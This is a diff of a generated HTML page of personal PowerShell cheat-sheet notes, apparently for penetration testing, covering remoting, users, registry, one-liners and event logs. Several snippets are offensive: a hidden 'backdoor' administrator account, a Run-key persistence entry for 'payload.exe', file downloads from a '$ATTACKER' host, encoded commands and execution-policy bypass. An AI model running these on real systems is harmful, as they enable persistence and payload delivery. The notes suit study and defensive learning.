 </div><div class="org-src-container">
-<pre class="src src-powershell"># WinRM must be enabled on target: Enable-PSRemoting
-# Run commands on remote machine
-Invoke-Command -ComputerName $TARGET -ScriptBlock { Get-Process }
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">WinRM must be enabled on target: Enable-PSRemoting
+</span><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Run commands on remote machine
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Invoke-Command</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ComputerName</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">$TARGET</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ScriptBlock</span> { <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Process</span> }
 
-# Interactive remote session
-Enter-PSSession -ComputerName $TARGET
-Enter-PSSession -ComputerName $TARGET -Credential (Get-Credential)
-Exit-PSSession
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Interactive remote session
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Enter-PSSession</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ComputerName</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">$TARGET</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Enter-PSSession</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ComputerName</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">$TARGET</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Credential</span> (<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Credential</span>)
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Exit-PSSession</span>
 
-# Pass credentials without prompt
-$cred = New-Object System.Management.Automation.PSCredential("user", (ConvertTo-SecureString "pass" -AsPlainText -Force))
-Enter-PSSession -ComputerName $TARGET -Credential $cred
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Pass credentials without prompt
+</span><span style="color: var(--clr-variable); background-color: var(--bg-variable);">$cred</span> = <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-Object</span> System.Management.Automation.PSCredential(<span style="color: var(--clr-string); background-color: var(--bg-string);">"user"</span>, (<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">ConvertTo-SecureString</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"pass"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-AsPlainText</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Force</span>))
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Enter-PSSession</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ComputerName</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">$TARGET</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Credential</span> <span style="color: var(--clr-variable); background-color: var(--bg-variable);">$cred</span>
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgce446e0" class="outline-2">
-<h2 id="orgce446e0">User and Group Management</h2>
-<div class="outline-text-2" id="text-orgce446e0">
+<div id="outline-container-org6d4f1e6" class="outline-2">
+<h2 id="org6d4f1e6">User and Group Management</h2>
+<div class="outline-text-2" id="text-org6d4f1e6">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_9ccce403cee34aabaf40f279638b20ff>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_9775d0b0ed7a462ca1a0c5bd238d357c>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_9ccce403cee34aabaf40f279638b20ff=document.querySelector('button[name=btn_9ccce403cee34aabaf40f279638b20ff]');
-copyBtnbtn_9ccce403cee34aabaf40f279638b20ff.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Local users\nGet-LocalUser\nNew-LocalUser -Name \"backdoor\" -Password (ConvertTo-SecureString \"Pass123!\" -AsPlainText -Force)\nAdd-LocalGroupMember -Group \"Administrators\" -Member \"backdoor\"\nRemove-LocalUser -Name \"backdoor\"\n\n# Domain (Active Directory module)\nGet-ADUser -Filter * | Select-Object Name, SamAccountName\nGet-ADGroupMember -Identity \"Domain Admins\"\nGet-ADComputer -Filter *\n`);copyBtnbtn_9ccce403cee34aabaf40f279638b20ff.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9ccce403cee34aabaf40f279638b20ff.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_9775d0b0ed7a462ca1a0c5bd238d357c=document.querySelector('button[name=btn_9775d0b0ed7a462ca1a0c5bd238d357c]');
+copyBtnbtn_9775d0b0ed7a462ca1a0c5bd238d357c.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Local users\nGet-LocalUser\nNew-LocalUser -Name \"backdoor\" -Password (ConvertTo-SecureString \"Pass123!\" -AsPlainText -Force)\nAdd-LocalGroupMember -Group \"Administrators\" -Member \"backdoor\"\nRemove-LocalUser -Name \"backdoor\"\n\n# Domain (Active Directory module)\nGet-ADUser -Filter * | Select-Object Name, SamAccountName\nGet-ADGroupMember -Identity \"Domain Admins\"\nGet-ADComputer -Filter *\n`);copyBtnbtn_9775d0b0ed7a462ca1a0c5bd238d357c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9775d0b0ed7a462ca1a0c5bd238d357c.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Local users
-Get-LocalUser
-New-LocalUser -Name "backdoor" -Password (ConvertTo-SecureString "Pass123!" -AsPlainText -Force)
-Add-LocalGroupMember -Group "Administrators" -Member "backdoor"
-Remove-LocalUser -Name "backdoor"
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Local users
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-LocalUser</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-LocalUser</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"backdoor"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Password</span> (<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">ConvertTo-SecureString</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Pass123!"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-AsPlainText</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Force</span>)
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Add-LocalGroupMember</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Group</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Administrators"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Member</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"backdoor"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Remove-LocalUser</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"backdoor"</span>
 
-# Domain (Active Directory module)
-Get-ADUser -Filter * | Select-Object Name, SamAccountName
-Get-ADGroupMember -Identity "Domain Admins"
-Get-ADComputer -Filter *
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Domain (Active Directory module)
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ADUser</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Filter</span> * | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Select-Object</span> Name, SamAccountName
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ADGroupMember</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Identity</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Domain Admins"</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ADComputer</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Filter</span> *
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orge403e04" class="outline-2">
-<h2 id="orge403e04">Registry</h2>
-<div class="outline-text-2" id="text-orge403e04">
+<div id="outline-container-orgea032a8" class="outline-2">
+<h2 id="orgea032a8">Registry</h2>
+<div class="outline-text-2" id="text-orgea032a8">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_06764f5c0e6246b9b08e277efb90eecf>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_89ae81286e0646b782ba0c1190d96e45>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_06764f5c0e6246b9b08e277efb90eecf=document.querySelector('button[name=btn_06764f5c0e6246b9b08e277efb90eecf]');
-copyBtnbtn_06764f5c0e6246b9b08e277efb90eecf.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Navigate registry like a filesystem\nSet-Location HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\nGet-ChildItem HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n\n# Read a value\nGet-ItemProperty -Path \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\"\n\n# Write a value (persistence)\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" \`\n  -Name \"Updater\" -Value \"C:\\Temp\\payload.exe\"\n\n# Delete a value\nRemove-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" \`\n  -Name \"Updater\"\n`);copyBtnbtn_06764f5c0e6246b9b08e277efb90eecf.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_06764f5c0e6246b9b08e277efb90eecf.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_89ae81286e0646b782ba0c1190d96e45=document.querySelector('button[name=btn_89ae81286e0646b782ba0c1190d96e45]');
+copyBtnbtn_89ae81286e0646b782ba0c1190d96e45.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Navigate registry like a filesystem\nSet-Location HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\nGet-ChildItem HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\n\n# Read a value\nGet-ItemProperty -Path \"HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\"\n\n# Write a value (persistence)\nSet-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" \`\n  -Name \"Updater\" -Value \"C:\\Temp\\payload.exe\"\n\n# Delete a value\nRemove-ItemProperty -Path \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" \`\n  -Name \"Updater\"\n`);copyBtnbtn_89ae81286e0646b782ba0c1190d96e45.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_89ae81286e0646b782ba0c1190d96e45.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Navigate registry like a filesystem
-Set-Location HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
-Get-ChildItem HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Navigate registry like a filesystem
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-Location</span> HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ChildItem</span> HKLM:\Software\Microsoft\Windows\CurrentVersion\Run
 
-# Read a value
-Get-ItemProperty -Path "HKLM:\Software\Microsoft\Windows\CurrentVersion\Run"
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Read a value
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ItemProperty</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Path</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"HKLM:\Software\Microsoft\Windows\CurrentVersion\Run"</span>
 
-# Write a value (persistence)
-Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" `
-  -Name "Updater" -Value "C:\Temp\payload.exe"
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Write a value (persistence)
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-ItemProperty</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Path</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"</span> `
+  <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Updater"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Value</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Temp\payload.exe"</span>
 
-# Delete a value
-Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" `
-  -Name "Updater"
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Delete a value
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Remove-ItemProperty</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Path</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"</span> `
+  <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Name</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Updater"</span>
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org0dd783f" class="outline-2">
-<h2 id="org0dd783f">Useful One-Liners</h2>
-<div class="outline-text-2" id="text-org0dd783f">
+<div id="outline-container-org829a4bf" class="outline-2">
+<h2 id="org829a4bf">Useful One-Liners</h2>
+<div class="outline-text-2" id="text-org829a4bf">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_f8c1b3183b264008a601fc88378e5ced>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_92b26a0621044db5b36d5ae7b12bb755>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f8c1b3183b264008a601fc88378e5ced=document.querySelector('button[name=btn_f8c1b3183b264008a601fc88378e5ced]');
-copyBtnbtn_f8c1b3183b264008a601fc88378e5ced.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Find files containing a string (recursive)\nGet-ChildItem -Recurse | Select-String \"password\" | Select-Object Path, Line\n\n# Download a file\nInvoke-WebRequest -Uri \"http://$ATTACKER/file.exe\" -OutFile \"C:\\Temp\\file.exe\"\n(New-Object Net.WebClient).DownloadFile(\"http://$ATTACKER/file.exe\",\"C:\\Temp\\file.exe\")\n\n# Base64 encode/decode (useful for payload delivery)\n[Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes(\"whoami\"))\n[System.Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(\"dwBoAG8AYQBtAGkA\"))\n\n# Execute base64-encoded command (common in offensive tooling)\npowershell -EncodedCommand <base64>\n\n# Check execution policy\nGet-ExecutionPolicy\nSet-ExecutionPolicy Bypass -Scope Process -Force   # bypass for current session\n\n# Bypass execution policy without changing it\npowershell -ExecutionPolicy Bypass -File script.ps1\n\n# Get system info\nGet-ComputerInfo\n[System.Environment]::OSVersion\n`);copyBtnbtn_f8c1b3183b264008a601fc88378e5ced.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f8c1b3183b264008a601fc88378e5ced.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_92b26a0621044db5b36d5ae7b12bb755=document.querySelector('button[name=btn_92b26a0621044db5b36d5ae7b12bb755]');
+copyBtnbtn_92b26a0621044db5b36d5ae7b12bb755.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Find files containing a string (recursive)\nGet-ChildItem -Recurse | Select-String \"password\" | Select-Object Path, Line\n\n# Download a file\nInvoke-WebRequest -Uri \"http://$ATTACKER/file.exe\" -OutFile \"C:\\Temp\\file.exe\"\n(New-Object Net.WebClient).DownloadFile(\"http://$ATTACKER/file.exe\",\"C:\\Temp\\file.exe\")\n\n# Base64 encode/decode (useful for payload delivery)\n[Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes(\"whoami\"))\n[System.Text.Encoding]::Unicode.GetString([Convert]::FromBase64String(\"dwBoAG8AYQBtAGkA\"))\n\n# Execute base64-encoded command (common in offensive tooling)\npowershell -EncodedCommand <base64>\n\n# Check execution policy\nGet-ExecutionPolicy\nSet-ExecutionPolicy Bypass -Scope Process -Force   # bypass for current session\n\n# Bypass execution policy without changing it\npowershell -ExecutionPolicy Bypass -File script.ps1\n\n# Get system info\nGet-ComputerInfo\n[System.Environment]::OSVersion\n`);copyBtnbtn_92b26a0621044db5b36d5ae7b12bb755.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_92b26a0621044db5b36d5ae7b12bb755.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Find files containing a string (recursive)
-Get-ChildItem -Recurse | Select-String "password" | Select-Object Path, Line
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Find files containing a string (recursive)
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ChildItem</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Recurse</span> | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Select-String</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"password"</span> | <span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Select-Object</span> Path, Line
 
-# Download a file
-Invoke-WebRequest -Uri "http://$ATTACKER/file.exe" -OutFile "C:\Temp\file.exe"
-(New-Object Net.WebClient).DownloadFile("http://$ATTACKER/file.exe","C:\Temp\file.exe")
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Download a file
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Invoke-WebRequest</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Uri</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$ATTACKER/file.exe"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-OutFile</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Temp\file.exe"</span>
+(<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">New-Object</span> Net.WebClient).DownloadFile(<span style="color: var(--clr-string); background-color: var(--bg-string);">"http://$ATTACKER/file.exe"</span>,<span style="color: var(--clr-string); background-color: var(--bg-string);">"C:\Temp\file.exe"</span>)
 
-# Base64 encode/decode (useful for payload delivery)
-[Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes("whoami"))
-[System.Text.Encoding]::Unicode.GetString([Convert]::FromBase64String("dwBoAG8AYQBtAGkA"))
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Base64 encode/decode (useful for payload delivery)
+</span><span style="color: #11c777;">[Convert]</span>::ToBase64String(<span style="color: #11c777;">[System.Text.Encoding]</span>::Unicode.GetBytes(<span style="color: var(--clr-string); background-color: var(--bg-string);">"whoami"</span>))
+<span style="color: #11c777;">[System.Text.Encoding]</span>::Unicode.GetString(<span style="color: #11c777;">[Convert]</span>::FromBase64String(<span style="color: var(--clr-string); background-color: var(--bg-string);">"dwBoAG8AYQBtAGkA"</span>))
 
-# Execute base64-encoded command (common in offensive tooling)
-powershell -EncodedCommand &lt;base64&gt;
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Execute base64-encoded command (common in offensive tooling)
+</span>powershell <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-EncodedCommand</span> &lt;base64&gt;
 
-# Check execution policy
-Get-ExecutionPolicy
-Set-ExecutionPolicy Bypass -Scope Process -Force   # bypass for current session
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Check execution policy
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ExecutionPolicy</span>
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Set-ExecutionPolicy</span> Bypass <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Scope</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">Process</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Force</span>   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># bypass for current session
+</span>
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Bypass execution policy without changing it
+</span>powershell <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-ExecutionPolicy</span> Bypass <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-File</span> script.ps1
 
-# Bypass execution policy without changing it
-powershell -ExecutionPolicy Bypass -File script.ps1
-
-# Get system info
-Get-ComputerInfo
-[System.Environment]::OSVersion
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Get system info
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-ComputerInfo</span>
+<span style="color: #11c777;">[System.Environment]</span>::OSVersion
 </pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-orgf96bb0c" class="outline-2">
-<h2 id="orgf96bb0c">Event Log Queries</h2>
-<div class="outline-text-2" id="text-orgf96bb0c">
+<div id="outline-container-orga545f1e" class="outline-2">
+<h2 id="orga545f1e">Event Log Queries</h2>
+<div class="outline-text-2" id="text-orga545f1e">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_8c4b480f4ace4694ab1280dabafea30c>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>POWERSHELL</span><button class='copyBtn' name=btn_9f40e07680674e858cb9de6fd5a62ef1>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8c4b480f4ace4694ab1280dabafea30c=document.querySelector('button[name=btn_8c4b480f4ace4694ab1280dabafea30c]');
-copyBtnbtn_8c4b480f4ace4694ab1280dabafea30c.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Query event logs\nGet-EventLog -LogName Security -Newest 50\nGet-EventLog -LogName Security -InstanceId 4624   # successful logons\nGet-WinEvent -LogName \"Microsoft-Windows-PowerShell/Operational\" -MaxEvents 100\n\n# Filter by time\nGet-EventLog -LogName System -After (Get-Date).AddHours(-24)\n`);copyBtnbtn_8c4b480f4ace4694ab1280dabafea30c.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8c4b480f4ace4694ab1280dabafea30c.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_9f40e07680674e858cb9de6fd5a62ef1=document.querySelector('button[name=btn_9f40e07680674e858cb9de6fd5a62ef1]');
+copyBtnbtn_9f40e07680674e858cb9de6fd5a62ef1.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Query event logs\nGet-EventLog -LogName Security -Newest 50\nGet-EventLog -LogName Security -InstanceId 4624   # successful logons\nGet-WinEvent -LogName \"Microsoft-Windows-PowerShell/Operational\" -MaxEvents 100\n\n# Filter by time\nGet-EventLog -LogName System -After (Get-Date).AddHours(-24)\n`);copyBtnbtn_9f40e07680674e858cb9de6fd5a62ef1.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9f40e07680674e858cb9de6fd5a62ef1.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-powershell"># Query event logs
-Get-EventLog -LogName Security -Newest 50
-Get-EventLog -LogName Security -InstanceId 4624   # successful logons
-Get-WinEvent -LogName "Microsoft-Windows-PowerShell/Operational" -MaxEvents 100
+<pre class="src src-powershell"><span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Query event logs
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-EventLog</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-LogName</span> Security <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-Newest</span> 50
+<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-EventLog</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-LogName</span> Security <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-InstanceId</span> 4624   <span style="color: var(--clr-comment); background-color: var(--bg-comment);"># successful logons
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-WinEvent</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-LogName</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">"Microsoft-Windows-PowerShell/Operational"</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-MaxEvents</span> 100
 
-# Filter by time
-Get-EventLog -LogName System -After (Get-Date).AddHours(-24)
+<span style="color: var(--clr-comment-delimiter); background-color: var(--bg-comment-delimiter);"># </span><span style="color: var(--clr-comment); background-color: var(--bg-comment);">Filter by time
+</span><span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-EventLog</span> <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-LogName</span> System <span style="color: var(--clr-constant); background-color: var(--bg-constant);">-After</span> (<span style="color: var(--function-clr-name); background-color: var(--function-bg-name);">Get-Date</span>).AddHours(-24)
 </pre>
 </div></div>
 
@@ -1199,9 +1181,9 @@ See <a href="20260206T060740--windows-event-logs__concept_cybersecurity.html">Wi
 </p>
 </div>
 </div>
-<div id="outline-container-org1aa2eeb" class="outline-2">
-<h2 id="org1aa2eeb">Tips</h2>
-<div class="outline-text-2" id="text-org1aa2eeb">
+<div id="outline-container-orgbd367ee" class="outline-2">
+<h2 id="orgbd367ee">Tips</h2>
+<div class="outline-text-2" id="text-orgbd367ee">
 <ul class="org-ul">
 <li>Use <code>Get-Help</code> and <code>Get-Command</code> constantly — PowerShell's
 built-in help is comprehensive and includes examples</li>
@@ -1221,20 +1203,6 @@ all PowerShell activity is logged on hardened environments</li>
 </div>
 </div>
 <div id="postamble" class="status">
-<div id='generated-footer' class='generated'><footer>
- <nav>
-<div class='separator'></div>
-<a class='nav-author'href='https://gregoryhugaerts.github.io' >
-gregoryhugaerts.github.io
-</a>
-<input id='nav-toggle-bot' class='nav-toggle' type='checkbox'>
-<label class='nav-button' for='nav-toggle-bot'><span/></label>
-<div class='separator menu-sep'></div>
-<ul class='nav-list'>
-</ul>
-</nav>
-</footer>
-</div>
 <script type="text/javascript">
 <!--/*--><![CDATA[/*><!--*/
 if (!document.cookie.split('; ').find(r => r.startsWith('mode'))) {
@@ -1242,7 +1210,6 @@ document.cookie = 'mode=dark'
 }
 document.cookie = 'light=modus-operandi-tinted'
 document.cookie = 'dark=modus-vivendi-tinted'
-document.cookie = 'options=collapsing:t__src-lang:t';
 /*
 ;; nice-org-html.js
 ;;==============================================================================
